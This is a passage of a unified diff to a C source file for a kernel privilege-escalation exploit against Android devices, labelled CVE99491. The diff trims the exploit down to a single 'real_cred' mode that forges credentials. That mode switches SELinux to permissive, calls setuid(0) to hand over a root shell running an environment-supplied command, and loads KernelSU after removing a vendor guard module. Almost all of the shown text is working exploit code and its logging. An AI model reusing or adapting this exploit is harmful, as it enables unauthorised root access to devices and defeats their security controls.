-                if (nt_write(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) == 0 &&
-                    nt_write(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS, 0, 0) == 0)
-                    disarmed = 1;
-            }
-            if (!disarmed)
-                abort_armed_and_park("outq disarm failed");
-            printf("[+] outq disarmed\n");
-            PLOG("outq disarmed\n");
-            disarm_mark();
-        }
-
-        /* 12-2. Enforcing stays 0 for the handover: sel_restore_word() above
-         * cleared it on purpose, and the shell below needs the permissive
-         * window to rmmod the vendor guard and run ksud.  The App passes
-         * CVE99491_KEEP_PERMISSIVE=1 for exactly this reason; only an explicit
-         * opt-out (no env) restores enforcing, and it does so AFTER the shell
-         * has been handed over -- flipping it here would make late-load.sh
-         * fail with EACCES on selinuxfs. */
-        if (!getenv("CVE99491_KEEP_PERMISSIVE")) {
-            int fd = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
-
-            if (fd >= 0) {
-                (void)!write(fd, "1", 1);
-                close(fd);
-            }
-            printf("[*] getenforce now %d\n", selinux_enforce_now());
-            PLOG("enforce=%d\n", selinux_enforce_now());
-        } else {
-            printf("[*] keep-permissive: enforce left at %d for the handover\n",
-                   selinux_enforce_now());
-            PLOG("keep permissive %d\n", selinux_enforce_now());
-        }
-    }
-
-    /* 13. Hand over.  CVE99491_SHELL_CMD is what the App sets (late-load.sh);
-     * the hard-coded id/getenforce probe used to shadow it, so this mode
-     * could never load KernelSU from the App. */
-    {
-        pid_t c = fork();
-        if (c == 0) {
-            /* copy_creds() gave this task cred == real_cred, so the commit
-             * path is safe here and settles the setuid(0) acceptance step
-             * on a normal committed cred. */
-            (void)setgid(0);
-            (void)setuid(0);
-            const char *sc = getenv("CVE99491_SHELL_CMD");
-            char shcmd[1024];
-
-            if (sc && *sc)
-                snprintf(shcmd, sizeof(shcmd), "%s 2>&1 | tee %s", sc,
-                         g_run_out);
-            else
-                snprintf(shcmd, sizeof(shcmd),
-                         "{ id; echo ---; getenforce; echo ---; "
-                         "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
-                         "/proc/self/status; } 2>&1 | tee %s", g_run_out);
-            execl("/system/bin/sh", "sh", "-c", shcmd, (char *)NULL);
-            fprintf(stderr, "[-] exec sh failed: %s\n", strerror(errno));
-            _exit(2);
-        }
-        if (c < 0)
-            abort_armed_and_park("shell fork failed");
-        printf("[+] shell pid %d\n", (int)c);
-    }
-    park_holder();
-}
 
 static void usage(FILE *out, const char *p) {
     fprintf(out,
-        "usage: %s --mode=MODE [--ksu] [--cache] [--spray N]\n"
+        "usage: %s [--mode=real_cred] [--ksu] [--cache] [--spray N]\n"
         "          [--spread N MS] [--cpu N] [--force-fire] [--syms PATH]\n"
         "          [--profile PATH]\n"
         "\n"
-        "--mode=MODE   Select exploit mode (default: real_cred)\n"
+        "--mode=MODE   Select exploit mode; only real_cred is supported\n"
+        "              (default and accepted value: real_cred)\n"
         "              real_cred   [verified]   forged-cred + inline KSU (full success on the verified target)\n"
-        "              tracefs     [non-mainline] tracefs direct-cred (maintained; 2026-11-22 rework 5/5)\n"
-        "              no-tracefs  [non-mainline] real_cred fork, swap + fork/exec KSU (maintained; 5/5 block)\n"
         "\n"
-        "  --ksu          Load KernelSU with the selected mode's strategy\n"
+        "  --ksu          Load KernelSU via the inline loader\n"
         "  --cache        Extract/cache ksud + kernelsu.ko only (no exploit,\n"
         "                 no KSU loading)\n"
         "  --spray N      skb spray count (profile default unless given)\n"
@@ -6565,17 +5465,10 @@ int main(int argc, char **argv) {
     int spray_given = 0, spread_given = 0, cpu_given = 0;
     int cpu = 0, ksu = 0, cache = 0;
     int cli_su_compat = -1, cli_adb_only = -1;
-    int mode = MODE_REAL_CRED;
-    int internal = 0; /* 1 = wait child, 2 = ksu-load child */
     int pm_probe = 0;
     int i;
 
-    if (argc > 1 && !strcmp(argv[1], "wait"))
-        internal = 1;
-    else if (argc > 1 && !strcmp(argv[1], "ksu-load"))
-        internal = 2;
-
-    if (!internal) {
+    {
         for (i = 1; i < argc; i++) {
             if (!strcmp(argv[i], "--mode") && i + 1 < argc)
                 mode_name = argv[++i];
@@ -6634,28 +5527,16 @@ int main(int argc, char **argv) {
                 return 2;
             }
         }
-        if (!strcmp(mode_name, "real_cred"))
-            mode = MODE_REAL_CRED;
-        else if (!strcmp(mode_name, "tracefs"))
-            mode = MODE_TRACEFS;
-        else if (!strcmp(mode_name, "no-tracefs"))
-            mode = MODE_NO_TRACEFS_FAKECRED;
-        else {
+        if (strcmp(mode_name, "real_cred") != 0) {
             fprintf(stderr, "[-] unknown mode: %s\n", mode_name);
             usage(stderr, argv[0]);
             return 2;
         }
         {
-            /* 0..7 was hard-coded when every target had eight cores; the App
-             * offers 0..CPU_MAX(15) and auto-selects the highest-frequency
-             * cluster's last core, so on a >8-core SoC the automatic choice
-             * landed on cpu8+ and the run died here with rc=2. */
-            long ncpu = sysconf(_SC_NPROCESSORS_CONF);
+            int ncpu = cpu_count();
 
-            if (ncpu < 1)
-                ncpu = 8;
-            if (cpu < 0 || cpu > ncpu - 1) {
-                fprintf(stderr, "[-] --cpu must be 0..%ld (this device has %ld)\n",
+            if (cpu < 0 || cpu >= ncpu) {
+                fprintf(stderr, "[-] --cpu must be 0..%d (this device has %d)\n",
                         ncpu - 1, ncpu);
                 return 2;
             }
@@ -6805,11 +5686,6 @@ int main(int argc, char **argv) {
     setenv("CVE99491_KSU_BIN_DIR", g_prof.ksu_ksu_bin_dir, 1);
     setenv("CVE99491_KSU_MODULES_DIR", g_prof.ksu_modules_dir, 1);
 
-    if (internal == 1)
-        return wait_child_main();
-    if (internal == 2)
-        return ksu_load_main(&g_prof);
-
     setvbuf(stdout, NULL, _IONBF, 0);
     setvbuf(stderr, NULL, _IONBF, 0);
     signal(SIGPIPE, SIG_IGN);
@@ -6820,10 +5696,8 @@ int main(int argc, char **argv) {
      *
      * It must be unlinked AFTER run_paths_init(): g_run_dir still holds its
      * compile-time default before that, so a custom --workdir would leave the
-     * real marker untouched and let a stale one pass the gate.  The internal
-     * subcommands (wait / ksu-load) must not unlink it either -- they are
-     * forked by a parent that may have just written the marker. */
-    if (!internal) {
+     * real marker untouched and let a stale one pass the gate. */
+    {
         char mk[256];
 
         snprintf(mk, sizeof(mk), "%s/DISARMED", g_run_dir);
@@ -6841,19 +5715,17 @@ int main(int argc, char **argv) {
         spread_ms = g_prof.spray_spread_ms;
     if (!cpu_given)
         cpu = (int)g_prof.spray_cpu;
+    if (cpu < 0 || cpu >= cpu_count()) {
+        fprintf(stderr, "[-] cpu %d is not available (device has %d CPUs)\n",
+                cpu, cpu_count());
+        return 2;
+    }
 
     if (cache) {
         int cr = ksu_cache_prepare(&g_prof);
 
         return cr == 0 ? 0 : 1;
     }
-    if (mode == MODE_TRACEFS)
-        fprintf(stderr, "[!] mode=tracefs is non-mainline (maintained; 2026-11-22 "
-                "rework 5/5); --mode=real_cred is the default\n");
-    else if (mode == MODE_NO_TRACEFS_FAKECRED)
-        fprintf(stderr, "[!] mode=no-tracefs is non-mainline (maintained); "
-                "its KSU path measured a 5/5 clean-boot block\n");
-
     if (ksu) {
         int syms_count = 0;
         char syms_err[64] = "";
@@ -6909,10 +5781,9 @@ int main(int argc, char **argv) {
         PLOG("preflight family_match=%d init=%u init_rule=%d tracefs=%d kallsyms=%d\n",
              fam_ok, g_prof.selinux_initialized_off, ini_ok, have_tr, have_ks);
 
-        /* 家族闸门：跑错档是现场真实发生过的故障（6.1 设备推了 6.6 的 profile，
-         * 结果写错 cred 偏移 → 能提权但随即崩溃）。这里直接拒绝，
-         * CVE99491_ALLOW_FAMILY_MISMATCH=1 可显式放行（仅用于排障）。 */
-        if (!fam_ok && !getenv("CVE99491_ALLOW_FAMILY_MISMATCH")) {
+        /* 家族闸门：跑错档会写错 cred 偏移 → 能提权但随即崩溃。
+         * 稳定版直接拒绝，不提供绕过开关。 */
+        if (!fam_ok) {
             printf("[-] profile family %s does not match kernel %s: refusing "
                    "(offsets would be wrong)\n", pfam, ufam);
             PLOG("family mismatch: profile=%s kernel=%s -> refuse\n", pfam, ufam);
@@ -6921,7 +5792,7 @@ int main(int argc, char **argv) {
     }
 
     /* Run fingerprint.  Without it a tool.log cannot be tied to a boot or a
-     * build, which is exactly what made the 6.1 field attribution impossible:
+     * build, which is exactly what made field attribution impossible:
      * we could not tell two runs apart, nor which binary/profile produced one. */
     {
         struct timespec rts;
@@ -6948,10 +5819,6 @@ int main(int argc, char **argv) {
         PLOG("run ts=%s boot=%.8s kver=%s cpu=%d spray=%ld meta=%s\n", iso,
              boot, g_prof.release, cpu, spray_n, (meta && *meta) ? meta : "-");
 
-        /* Binary identity.  A field log must say which build produced it --
-         * the 6.1 sessions mixed 1.3.8(76)/(77)/(78)/(79) runs in one
-         * directory and nothing in the log distinguished them. */
-        PLOG("binary build=%s %s\n", __DATE__, __TIME__);
         /* The two profile offsets that decide whether a restore is correct.
          * rootcause-2 had to reverse-engineer these from read-back bytes
          * because no log line ever stated them. */
@@ -7079,50 +5946,5 @@ int main(int argc, char **argv) {
         .spread_ms = spread_ms,
         .syms_path = syms_path,
     };
-        /* Kernel-family auto-mode.
-     *
-     * The real_cred endgame installs the forged cred by writing task->cred /
-     * real_cred through the chain.  On kernels older than 6.5 the uinput chain
-     * usually fails to arm, and the pad chain cannot carry that pointer swap
-     * (the record's type word lands on real_cred[6..7] and every pad fire
-     * dereferences it via sched_getaffinity -> __task_cred), so P0 refuses.
-     * The tracefs endgame needs no pointer write at all: it patches the exec'd
-     * child's cred in place, which works with SELinux left enforcing.
-     * Kept available as an explicit mode; nothing selects it automatically
-     * any more (see the kernel-family policy below). */
-    /* Kernel-family mode policy.
-     *
-     * Old kernels (< 6.5) used to be pushed onto tracefs automatically.  Field
-     * data says that was the wrong call: on 6.1 the real_cred chain reached
-     * <swap 1 + cred == real_cred> in 10 of the 11 payload runs in which the
-     * uinput chain armed, i.e. the pointer swap is the path that actually
-     * works there -- tracefs then failed earlier, at the reclaim step.  So we
-     * now keep real_cred as the default on every family and rely on P0 to
-     * refuse cleanly when the uinput chain cannot be armed.
-     *
-     * CVE99491_PREFER_TRACEFS=1 selects the in-place path explicitly (used by
-     * the 6.1 A/B tests); CVE99491_TEST_KVER overrides the release string that
-     * decision reads, so it changes the mode too -- it is not host-side only. */
-    if (mode == MODE_REAL_CRED && getenv("CVE99491_PREFER_TRACEFS")) {
-        int kmaj = 0, kmin = 0;
-        const char *ver = getenv("CVE99491_TEST_KVER");
-        const char *rel = (ver && *ver) ? ver : g_prof.release;
-
-        if (sscanf(rel, "%d.%d", &kmaj, &kmin) == 2) {
-            printf("[*] CVE99491_PREFER_TRACEFS set: using tracefs (in-place "
-                   "cred) mode on %s\n", g_prof.release);
-            PLOG("explicit tracefs on %s\n", g_prof.release);
-            mode = MODE_TRACEFS;
-        }
-    }
-
-switch (mode) {
-    case MODE_TRACEFS:
-        return run_tracefs(&a, base, slide, &o);
-    case MODE_NO_TRACEFS_FAKECRED:
-        return run_no_tracefs_fakecred(&a, base, slide, &o);
-    case MODE_REAL_CRED:
-    default:
-        return run_real_cred(&a, base, slide, &o);
-    }
+    return run_real_cred(&a, base, slide, &o);
 }
